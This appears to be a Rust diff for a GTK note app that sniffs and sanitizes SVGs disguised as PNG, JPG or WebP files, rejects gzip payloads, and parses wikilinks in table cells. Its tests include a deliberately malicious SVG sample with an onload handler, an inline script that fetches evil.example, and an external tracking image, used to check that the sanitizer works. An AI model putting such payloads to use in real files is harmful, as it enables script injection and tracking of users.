@@ -239,12 +239,40 @@ fn decode_local_image(path: &Path) -> Result<(gdk::Texture, usize, usize), Strin
     Ok(decoded)
 }
 
+fn looks_like_svg_bytes(raw: &[u8]) -> bool {
+    let mut slice = raw;
+    if let Some(rest) = slice.strip_prefix(&[0xEF, 0xBB, 0xBF]) {
+        slice = rest;
+    }
+    loop {
+        while let Some((&b, rest)) = slice.split_first() {
+            if b.is_ascii_whitespace() {
+                slice = rest;
+            } else {
+                break;
+            }
+        }
+        if slice.starts_with(b"<!--") {
+            if let Some(end) = slice.windows(3).position(|w| w == b"-->") {
+                slice = &slice[end + 3..];
+                continue;
+            }
+            return false;
+        }
+        break;
+    }
+    let head = &slice[..slice.len().min(64)];
+    let lower = head.to_ascii_lowercase();
+    lower.starts_with(b"<svg") || lower.starts_with(b"<?xml") || lower.starts_with(b"<!doctype svg")
+}
+
 fn decode_local_image_uncached(path: &Path) -> Result<(gdk::Texture, usize, usize), String> {
     let raw = std::fs::read(path).map_err(|_| "image.missing".to_string())?;
-    let is_svg = path
+    let is_svg_ext = path
         .extension()
         .and_then(|e| e.to_str())
         .is_some_and(|e| e.eq_ignore_ascii_case("svg"));
+    let is_svg = is_svg_ext || looks_like_svg_bytes(&raw);
 
     if is_svg {
         let sanitized =
@@ -269,6 +297,11 @@ fn decode_local_image_uncached(path: &Path) -> Result<(gdk::Texture, usize, usiz
         ));
     }
 
+    // 禁止 gzip 压缩载荷（如 .svgz 伪装其他后缀）落入 PixbufLoader 触发未清洗 librsvg 解析。
+    if raw.starts_with(&[0x1f, 0x8b]) {
+        return Err("image.svg_unsupported".to_string());
+    }
+
     let bytes = glib::Bytes::from_owned(raw);
     if let Ok(tex) = gdk::Texture::from_bytes(&bytes) {
         return Ok((tex, 0, 0));
@@ -278,6 +311,15 @@ fn decode_local_image_uncached(path: &Path) -> Result<(gdk::Texture, usize, usiz
     loader
         .write(bytes.as_ref())
         .map_err(|_| "image.decode_failed".to_string())?;
+    if loader.format().is_some_and(|fmt| {
+        fmt.name().is_some_and(|n| n.eq_ignore_ascii_case("svg"))
+            || fmt.mime_types().iter().any(|m| {
+                m.eq_ignore_ascii_case("image/svg+xml") || m.eq_ignore_ascii_case("image/svg")
+            })
+    }) {
+        let _ = loader.close();
+        return Err("image.svg_unsupported".to_string());
+    }
     loader
         .close()
         .map_err(|_| "image.decode_failed".to_string())?;
@@ -783,8 +825,74 @@ pub fn build_table_widget(
 
 #[derive(Clone)]
 enum CellLinkAction {
-    Note(String),
+    Note(String, Option<String>),
     Uri(String),
+}
+
+/// 从单元格 Markdown 源按序提取 `[[target(#heading)?(|alias)?]]` 的真实 `(target, heading)`。
+pub fn wikilink_cell_targets(source: &str) -> Vec<(String, Option<String>)> {
+    let mut out = Vec::new();
+    let bytes = source.as_bytes();
+    let mut i = 0usize;
+    let mut in_code_ticks = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'`' {
+            let mut ticks = 0usize;
+            while i + ticks < bytes.len() && bytes[i + ticks] == b'`' {
+                ticks += 1;
+            }
+            if in_code_ticks == 0 {
+                in_code_ticks = ticks;
+            } else if in_code_ticks == ticks {
+                in_code_ticks = 0;
+            }
+            i += ticks;
+            continue;
+        }
+        if in_code_ticks > 0 {
+            i += 1;
+            continue;
+        }
+        if bytes[i] == b'\\' && i + 1 < bytes.len() {
+            i += 2;
+            continue;
+        }
+        if bytes[i] == b'!'
+            && i + 2 < bytes.len()
+            && bytes[i + 1] == b'['
+            && bytes[i + 2] == b'['
+            && let Some(close) = source[i + 3..].find("]]")
+        {
+            i = i + 3 + close + 2;
+            continue;
+        }
+        if i + 1 < bytes.len()
+            && bytes[i] == b'['
+            && bytes[i + 1] == b'['
+            && let Some(close) = source[i + 2..].find("]]")
+        {
+            let inner = &source[i + 2..i + 2 + close];
+            if !inner.contains('\n') && !inner.trim().is_empty() {
+                let target_part = if let Some(pipe) = inner.find('|') {
+                    inner[..pipe].strip_suffix('\\').unwrap_or(&inner[..pipe])
+                } else {
+                    inner
+                };
+                let (raw_target, raw_heading) = match target_part.split_once('#') {
+                    Some((t, h)) => (t.trim(), Some(h.trim())),
+                    None => (target_part.trim(), None),
+                };
+                let heading = raw_heading.filter(|h| !h.is_empty()).map(str::to_string);
+                if !raw_target.is_empty() || heading.is_some() {
+                    out.push((raw_target.to_string(), heading));
+                }
+            }
+            i = i + 2 + close + 2;
+            continue;
+        }
+        i += 1;
+    }
+    out
 }
 
 #[allow(clippy::too_many_arguments)]
@@ -799,6 +907,7 @@ fn attach_simple_cell_links(
     on_open_uri: Option<LinkOpenUriCallback>,
 ) {
     let mut link_ranges: Vec<(i32, i32, CellLinkAction)> = Vec::new();
+    let mut wiki_targets = wikilink_cell_targets(source).into_iter();
     for run in runs {
         if run.mask & (1 << 18) == 0 {
             continue;
@@ -807,11 +916,13 @@ fn attach_simple_cell_links(
         let ce = mapper.utf16_to_char((run.start + run.length) as usize);
         let b0 = mapper.char_to_byte(cs);
         let b1 = mapper.char_to_byte(ce);
-        if let Some(target) = text.get(b0..b1) {
+        if let Some((target, heading)) = wiki_targets.next() {
+            link_ranges.push((cs as i32, ce as i32, CellLinkAction::Note(target, heading)));
+        } else if let Some(target) = text.get(b0..b1) {
             link_ranges.push((
                 cs as i32,
                 ce as i32,
-                CellLinkAction::Note(target.to_string()),
+                CellLinkAction::Note(target.to_string(), None),
             ));
         }
     }
@@ -857,9 +968,9 @@ fn attach_simple_cell_links(
         };
         gesture.set_state(gtk4::EventSequenceState::Claimed);
         match action {
-            CellLinkAction::Note(target) => {
+            CellLinkAction::Note(target, heading) => {
                 if let Some(ref cb) = on_open_link {
-                    cb(target.clone(), None);
+                    cb(target.clone(), heading.clone());
                 }
             }
             CellLinkAction::Uri(url) => {
@@ -1123,6 +1234,67 @@ mod tests {
                     }
                 }
             },
+        );
+    }
+
+    #[test]
+    fn l17b_f21_disguised_png_svg_is_sniffed_and_sanitized() {
+        let dir = tempfile::tempdir().unwrap();
+        let malicious_svg =
+            br##"<svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" onload="alert(1)">
+  <script>fetch("https://evil.example/")</script>
+  <image href="https://evil.example/track.png" width="10" height="10"/>
+  <rect width="32" height="32" fill="#22c55e"/>
+</svg>"##;
+        let disguised_png = dir.path().join("disguised.png");
+        std::fs::write(&disguised_png, malicious_svg).unwrap();
+        let (tex, ext_refs, scripts) = decode_local_image_uncached(&disguised_png)
+            .expect("sniffed SVG should sanitize and decode");
+        assert!(tex.width() > 0 && tex.height() > 0);
+        assert!(ext_refs >= 1, "伪装 .png 的 SVG 外部引用必须被清洗");
+        assert!(scripts >= 2, "伪装 .png 的 SVG 脚本与事件必须被清洗");
+
+        // 带 UTF-8 BOM + <?xml ...?> + 注释前缀的伪装 .jpg 同样必须嗅探清洗
+        let mut bom_svg = vec![0xEF, 0xBB, 0xBF];
+        bom_svg.extend_from_slice(b"<?xml version=\"1.0\"?>\n<!-- disguise -->\n");
+        bom_svg.extend_from_slice(malicious_svg);
+        let disguised_jpg = dir.path().join("bom.jpg");
+        std::fs::write(&disguised_jpg, &bom_svg).unwrap();
+        let (_, ext2, scr2) = decode_local_image_uncached(&disguised_jpg)
+            .expect("BOM SVG should sanitize and decode");
+        assert!(ext2 >= 1 && scr2 >= 2);
+
+        // 带前导空白与 XML 注释的伪装 .webp 同样必须嗅探清洗
+        let mut comment_svg = b"  \n<!-- disguise -->\n".to_vec();
+        comment_svg.extend_from_slice(malicious_svg);
+        let disguised_webp = dir.path().join("comment.webp");
+        std::fs::write(&disguised_webp, &comment_svg).unwrap();
+        let (_, ext3, scr3) = decode_local_image_uncached(&disguised_webp)
+            .expect("comment-prefixed SVG should sanitize and decode");
+        assert!(ext3 >= 1 && scr3 >= 2);
+
+        // gzip 压缩头伪装图片必须拒绝
+        let fake_gz = dir.path().join("packed.png");
+        std::fs::write(&fake_gz, [0x1f, 0x8b, 0x08, 0x00, 0x00, 0x00]).unwrap();
+        assert!(decode_local_image_uncached(&fake_gz).is_err());
+        eprintln!("PASS [non-skipped]: l17b_f21_disguised_png_svg_is_sniffed_and_sanitized");
+    }
+
+    #[test]
+    fn l17b_f22_table_cell_wikilinks_extract_real_target_and_heading() {
+        let targets = wikilink_cell_targets(
+            "见 [[RealNote|显示别名]]、`[[CodeIgnore]]`、![[EmbedIgnore]]、[[Guide#安装步骤|点我]] 与 [[EscNote\\|表格管道别名]]",
+        );
+        assert_eq!(
+            targets,
+            vec![
+                ("RealNote".to_string(), None),
+                ("Guide".to_string(), Some("安装步骤".to_string())),
+                ("EscNote".to_string(), None),
+            ]
+        );
+        eprintln!(
+            "PASS [non-skipped]: l17b_f22_table_cell_wikilinks_extract_real_target_and_heading"
         );
     }
 }
